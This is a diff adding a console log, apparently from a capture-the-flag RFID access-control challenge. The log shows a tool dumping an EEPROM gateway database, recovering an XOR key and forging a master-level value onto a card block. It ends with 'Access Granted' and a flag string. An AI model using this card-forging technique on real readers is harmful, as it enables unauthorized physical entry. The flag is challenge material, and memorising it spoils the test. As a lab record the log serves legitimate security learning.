@@ -1,0 +1,31 @@
+[*] dumping EEPROM config DB...
+[+] XOR key (black-box recovered): 2CBCBB4C7B3C   (decoy get_mac is NOT the key)
+[+] gateway DB:
+      Lobby_GW    102030   0x01
+      Office_GW   4C7B3C   0x02
+      Floor1_GW   445566   0x03
+      ,loor2_GW   778899   0x03
+      Server_GW   8899AA   0x05
+      Storage_GW  112233   0x01
+      Master_GW   C70A1D   0x99  <= MASTER
+      Garage_GW   DEADBE   0x02
+      Garden_GW   556677   0x01
+      Vault_GW    FEEDFA   0x10
+[+] forge target for block 5: C70A1D99
+[*] write_block 5 C70A1D99 issued - gateway is waiting for the card.
+
+>>> TAP AND HOLD the card on the reader NOW (15 s window).
+>>> press ENTER here the instant the card is on the reader... 
+[+] write ok.
+
+>>> TAP the card again to run the access check.
+>>> press ENTER here the instant the card is on the reader... 
+
+--- gateway response ---
+[10256] RFID Card presented (UID: 067FC906)
+[10266] [AUDIT] Tap session logged: count=2 (Last visit status : Gateway MAC Suffix: 0F:E0:CC Response: 0x99 (Access Granted))
+[10272] [AUDIT] Session counter updated to 3.
+[10279] [ACCESS-CTL] Primary gateway authorization verified! Access Granted.
+esc_2026{eeprom_master_ce583cd74a2a2b63}
+
+[+] FLAG: esc_2026{eeprom_master_ce583cd74a2a2b63}
